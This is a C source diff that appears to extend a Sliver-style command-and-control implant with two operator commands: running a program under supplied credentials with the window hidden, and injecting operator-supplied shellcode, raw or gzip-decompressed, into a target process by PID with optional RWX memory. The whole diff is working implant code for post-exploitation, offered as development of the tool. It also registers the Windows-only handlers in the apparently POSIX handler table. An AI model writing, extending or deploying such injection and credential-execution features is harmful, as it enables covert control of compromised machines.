@@ -16,6 +16,9 @@
 #include "sliver/dllload.h"
 #include "sliver/services.h"
 #include "sliver/token.h"
+#include "sliver/runas.h"
+#include "sliver/inject.h"
+#include "sliver/crypto.h"
 #include "sliver/proc.h"
 
 /* Forward declaration: the handler table lives above the implementations. */
@@ -1669,6 +1672,174 @@ static int handle_start_service(const sliver_envelope_t *req, sliver_buf_t *out)
 }
 #endif
 
+
+/* --- v0.22 W2: RunAs (28 -> 29) and TaskReq (2 -> 2, shellcode injection) ---- */
+static int sliver_runas_decode(const void *data, size_t len, char *user, size_t ucap, char *program,
+                               size_t pcap, char *args, size_t acap, char *domain, size_t dcap,
+                               char *password, size_t wcap, int *hide_window, int *net_only) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  int rc;
+
+  user[0] = 0;
+  program[0] = 0;
+  args[0] = 0;
+  domain[0] = 0;
+  password[0] = 0;
+  *hide_window = 0;
+  *net_only = 0;
+  sliver_reader_init(&r, data, len);
+  while ((rc = sliver_reader_next(&r, &field, &wire)) == 0) {
+    char *dst = NULL;
+    size_t cap = 0;
+    size_t n = 0;
+    const uint8_t *bytes = NULL;
+    uint64_t v = 0;
+    if (wire == 0) {
+      if (sliver_reader_varint(&r, &v) != 0) {
+        return -1;
+      }
+      if (field == 6) {
+        *hide_window = (int)(v & 1u);
+      } else if (field == 7) {
+        *net_only = (int)(v & 1u);
+      }
+      continue;
+    }
+    switch (field) {
+      case 1: dst = user; cap = ucap; break;
+      case 2: dst = program; cap = pcap; break;
+      case 3: dst = args; cap = acap; break;
+      case 4: dst = domain; cap = dcap; break;
+      case 5: dst = password; cap = wcap; break;
+      default: break;
+    }
+    if (dst == NULL) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return -1;
+      }
+      continue;
+    }
+    if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+      return -1;
+    }
+    if (n >= cap) {
+      n = cap - 1;
+    }
+    memcpy(dst, bytes, n);
+    dst[n] = 0;
+  }
+  return rc == 1 ? 0 : -1;
+}
+
+static int handle_runas(const sliver_envelope_t *req, sliver_buf_t *out) {
+  char user[256];
+  char program[512];
+  char args[512];
+  char domain[256];
+  char password[256];
+  int hide_window = 0;
+  int net_only = 0;
+  char output[4096];
+  size_t output_len = 0;
+
+  if (sliver_runas_decode(req->data, req->data_len, user, sizeof(user), program, sizeof(program),
+                          args, sizeof(args), domain, sizeof(domain), password, sizeof(password),
+                          &hide_window, &net_only) != 0 ||
+      user[0] == 0 || program[0] == 0) {
+    return sliver_empty_response_encode(out, "runas: Username and ProcessName are required");
+  }
+  if (sliver_run_as(user, password, domain, program, args, hide_window, net_only, output,
+                    sizeof(output), &output_len) != 0) {
+    char err[256];
+    (void)snprintf(err, sizeof(err), "runas: could not start '%.120s' as '%.80s'", program, user);
+    return sliver_empty_response_encode(out, err);
+  }
+  LOG_DEBUG("rpc: runas %s ok (%u bytes of output)", user, (unsigned)output_len);
+  if (sliver_buf_put_string(out, 1, output) != 0) {
+    return -1;
+  }
+  return sliver_buf_put_bytes(out, 9, NULL, 0) == 0 ? 0 : 0; /* Response{} stays empty */
+}
+
+/* TaskReq { Encoder=1, RWXPages=2, Pid=3, Data=4 } -> run shellcode inside Pid. */
+static int handle_task(const sliver_envelope_t *req, sliver_buf_t *out) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  int rc;
+  char encoder[32];
+  int rwx_pages = 0;
+  uint32_t pid = 0;
+  const unsigned char *data = NULL;
+  size_t data_len = 0;
+
+  encoder[0] = 0;
+  sliver_reader_init(&r, req->data, req->data_len);
+  while ((rc = sliver_reader_next(&r, &field, &wire)) == 0) {
+    uint64_t v = 0;
+    if (field == 4 && wire == 2) {
+      if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
+        return sliver_empty_response_encode(out, "task: malformed payload");
+      }
+      continue;
+    }
+    if (wire == 2) {
+      if (field == 1) {
+        size_t n = 0;
+        const uint8_t *bytes = NULL;
+        if (sliver_reader_bytes(&r, &bytes, &n) != 0) {
+          return sliver_empty_response_encode(out, "task: malformed encoder");
+        }
+        if (n >= sizeof(encoder)) {
+          n = sizeof(encoder) - 1;
+        }
+        memcpy(encoder, bytes, n);
+        encoder[n] = 0;
+        continue;
+      }
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "task: malformed request");
+      }
+      continue;
+    }
+    if (sliver_reader_varint(&r, &v) != 0) {
+      return sliver_empty_response_encode(out, "task: malformed request");
+    }
+    if (field == 2) {
+      rwx_pages = (int)(v & 1u);
+    } else if (field == 3) {
+      pid = (uint32_t)v;
+    }
+  }
+  if (data == NULL || data_len == 0 || pid == 0) {
+    return sliver_empty_response_encode(out, "task: Pid and Data are required");
+  }
+  {
+    unsigned char *plain = NULL;
+    size_t plain_len = 0;
+    const unsigned char *payload = data;
+    size_t payload_len = data_len;
+    char err[192];
+
+    /* "gzip" is what the msf path sends; anything else is taken as raw shellcode. */
+    if (strcmp(encoder, "gzip") == 0) {
+      if (sliver_gzip_decompress(data, data_len, &plain, &plain_len, 8u * 1024u * 1024u) != 0) {
+        return sliver_empty_response_encode(out, "task: gzip payload could not be decompressed");
+      }
+      payload = plain;
+      payload_len = plain_len;
+    }
+    if (sliver_inject_shellcode(pid, payload, payload_len, rwx_pages) != 0) {
+      free(plain);
+      (void)snprintf(err, sizeof(err), "task: injection into pid %u failed", (unsigned)pid);
+      return sliver_empty_response_encode(out, err);
+    }
+    free(plain);
+  }
+  LOG_DEBUG("rpc: task injected %u bytes into pid %u", (unsigned)data_len, (unsigned)pid);
+  return sliver_empty_response_encode(out, NULL);
+}
+
 static const rpc_entry_t g_handlers[] = {
     /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
      * POSIX build answered no liveness probe at all (the server then declared the
@@ -1705,6 +1876,8 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_GREP_REQ, SLIVER_MSG_GREP_REQ, handle_grep_v2},
 #if defined(_WIN32)
     {SLIVER_MSG_MAKE_TOKEN_REQ, SLIVER_MSG_MAKE_TOKEN, handle_make_token},
+    {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
+    {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
     {SLIVER_MSG_INVOKE_GETSYSTEM_REQ, SLIVER_MSG_GETSYSTEM, handle_getsystem},
     {SLIVER_MSG_REGISTRY_READ_HIVE_REQ, SLIVER_MSG_REGISTRY_READ_HIVE_REQ,
      handle_reg_read_hive},
@@ -1735,6 +1908,8 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_UNSET_ENV_REQ, SLIVER_MSG_UNSET_ENV, handle_unsetenv_posix},
     {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
     {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
+    {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
+    {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported_posix},
